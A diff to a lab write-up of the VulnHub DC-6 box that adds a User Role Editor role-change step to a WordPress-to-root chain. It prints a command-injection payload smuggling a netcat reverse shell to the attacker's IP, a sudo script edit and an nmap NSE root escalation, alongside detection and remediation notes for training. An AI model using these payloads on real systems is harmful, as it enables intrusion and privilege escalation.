@@ -3,7 +3,7 @@ title: "DC-6: WordPress Password Guessing to Root via a Writable Script and Sudo
 type: lab
 section: "Extra practice: EH practical exam prep"
 source: VulnHub
-attack: [T1595.001, T1595.002, T1110.001, T1078, T1190, T1059.004, T1552.001, T1548.003]
+attack: [T1595.001, T1595.002, T1110.001, T1078, T1190, T1098, T1059.004, T1552.001, T1548.003]
 tools: [netdiscover, Nmap, WPScan, SearchSploit, netcat, SSH]
 tags: [vulnhub, boot2root, wordpress, command-injection, password-guessing, sudo, privilege-escalation]
 ---
@@ -42,36 +42,39 @@ Fully compromise DC-6 (VulnHub) from my own Kali machine on a VirtualBox host-on
 
 4. Logged in to WordPress as `mark`. The dashboard includes the **Plainview Activity Monitor** plugin, whose **Tools** tab has an "IP tools" form with Convert and Lookup buttons.
 
-5. SearchSploit listed an authenticated command injection for this plugin (CVE-2018-15877, EDB-45274): the `ip` field used by Lookup isn't sanitised. I first copied the public HTML proof of concept and adapted it as `shell.html`, then typed the payload straight into the plugin's own form:
+5. SearchSploit listed an authenticated command injection for this plugin (CVE-2018-15877, EDB-45274): the `ip` field used by Lookup isn't sanitised. I copied the public HTML proof of concept and adapted it as `shell.html`.
+
+6. Made `mark` an administrator. The site also runs the User Role Editor plugin, and versions before 4.25 don't check whether a user may change roles (EDB-44595). I edited the request that updates `mark`'s profile and added `ure_other_roles=administrator`. The Users page then listed `mark` as an administrator.
+
+7. Typed the command injection payload straight into Activity Monitor's own form:
    ```
    google.fr|nc 192.168.56.102 4444 -e /bin/bash
    ```
+   Pressing **Lookup** gave me a reverse shell as `www-data` on my netcat listener. `mark` could already open Activity Monitor before the role change.
 
-6. Pressing **Lookup** gave me a reverse shell as `www-data` on my netcat listener.
+8. Explored `/home` as `www-data`. A first `su graham` failed because I had the password wrong. The note `/home/mark/stuff/things-to-do.txt` recorded a new user, `graham`, together with the password.
 
-7. Explored `/home` as `www-data`. A first `su graham` failed because I had the password wrong. The note `/home/mark/stuff/things-to-do.txt` recorded a new user, `graham`, together with the password.
-
-8. Logged in as `graham` over SSH from the `www-data` shell and ran `sudo -l`:
+9. Logged in as `graham` over SSH from the `www-data` shell and ran `sudo -l`:
    ```
    User graham may run the following commands on dc-6:
        (jens) NOPASSWD: /home/jens/backups.sh
    ```
    `graham` could also edit that script, so he could run any command as `jens`.
 
-9. Added `/bin/bash` as a new last line of `/home/jens/backups.sh` and ran it with `sudo -u jens /home/jens/backups.sh`. The original `tar` line failed with "Permission denied", then the new line gave me a shell as `jens`. `sudo -l` as `jens`:
-   ```
-   User jens may run the following commands on dc-6:
-       (root) NOPASSWD: /usr/bin/nmap
-   ```
+10. Added `/bin/bash` as a new last line of `/home/jens/backups.sh` and ran it with `sudo -u jens /home/jens/backups.sh`. The original `tar` line failed with "Permission denied", then the new line gave me a shell as `jens`. `sudo -l` as `jens`:
+    ```
+    User jens may run the following commands on dc-6:
+        (root) NOPASSWD: /usr/bin/nmap
+    ```
 
-10. Nmap can run scripts through the Nmap Scripting Engine (NSE), and those scripts can start other programs. Wrote a one-line script and ran it as root:
+11. Nmap can run scripts through the Nmap Scripting Engine (NSE), and those scripts can start other programs. Wrote a one-line script and ran it as root:
     ```
     echo "os.execute('/bin/sh')" > /tmp/root.nse
     sudo nmap --script=/tmp/root.nse
     ```
     This went straight to a root shell, confirmed with `whoami`.
 
-11. Read `/root/theflag.txt`, the box's own congratulations message.
+12. Read `/root/theflag.txt`, the box's own congratulations message.
 
 ## What I found
 
@@ -79,6 +82,7 @@ Each step relied on a weakness left by the one before:
 
 - `mark`'s WordPress password was in a public wordlist, and nothing slowed down about 12,500 attempts.
 - The Plainview Activity Monitor plugin had a known command injection (CVE-2018-15877), which gave authenticated RCE once I had a login.
+- The User Role Editor plugin let an ordinary user make himself an administrator, because it didn't check who was asking.
 - `graham`'s Linux password was written in plain text in a note in `mark`'s home directory, readable by the web server account.
 - A `sudo` rule let `graham` run a script as `jens`, and `graham` could edit that script. That is the same as letting him run anything as `jens`.
 - A `sudo` rule let `jens` run `nmap` as root. NSE scripts can start other programs, so this is full root access.
@@ -229,6 +233,7 @@ Each step relied on a weakness left by the one before:
 | Credential Access | [T1110.001 Brute Force: Password Guessing](https://attack.mitre.org/techniques/T1110/001/) | Filtered `rockyou.txt` list tried against WordPress |
 | Initial Access | [T1078 Valid Accounts](https://attack.mitre.org/techniques/T1078/) | Logins as `mark` and `graham` with recovered passwords |
 | Initial Access | [T1190 Exploit Public-Facing Application](https://attack.mitre.org/techniques/T1190/) | Command injection in Plainview Activity Monitor (CVE-2018-15877) |
+| Privilege Escalation | [T1098 Account Manipulation](https://attack.mitre.org/techniques/T1098/) | `mark` given the administrator role through User Role Editor |
 | Execution | [T1059.004 Command and Scripting Interpreter: Unix Shell](https://attack.mitre.org/techniques/T1059/004/) | Reverse shell as `www-data` |
 | Credential Access | [T1552.001 Unsecured Credentials: Credentials In Files](https://attack.mitre.org/techniques/T1552/001/) | Password in `things-to-do.txt` |
 | Privilege Escalation | [T1548.003 Abuse Elevation Control Mechanism: Sudo and Sudo Caching](https://attack.mitre.org/techniques/T1548/003/) | `sudo` rules for `backups.sh` and `nmap` |
@@ -237,6 +242,7 @@ Each step relied on a weakness left by the one before:
 
 - **WordPress password attack:** a burst of failed logins from one source across a fixed set of usernames. The Activity Monitor plugin's own log recorded it clearly, including the `WPScan` User-Agent. An attacker can change the User-Agent, so the failure rate per source is the more reliable signal.
 - **Plugin command injection (CVE-2018-15877):** a `POST` to `wp-admin/admin.php?page=plainview_activity_monitor&tab=activity_tools` with an `ip` value that contains `|`, `;` or a command name. The value is in the POST body, so this needs a WAF or application logging.
+- **Role change:** a `POST` to `wp-admin/profile.php` that contains `ure_other_roles`, or an account that becomes an administrator without another administrator changing it.
 - **Reverse shell:** `www-data` starting `nc` or a shell.
 - **Editable script in a sudo rule:** compare every script named in sudoers with its file permissions. The user who may run it must not be able to change it.
 - **Nmap escalation:** `sudo nmap --script=` with a script from `/tmp` or a home directory, followed by a shell under the `nmap` process.
@@ -270,6 +276,7 @@ level: high
 ## Fix/remediation
 
 - Update or remove Plainview Activity Monitor. CVE-2018-15877 was fixed in version 20180826.
+- Update User Role Editor to 4.25 or later.
 - Limit WordPress login attempts, use MFA, and check passwords against a breached-password list.
 - Don't store passwords in notes, and keep home directories unreadable to the web server account.
 - Make any script named in a `sudo` rule owned by root and not writable by the user who may run it.
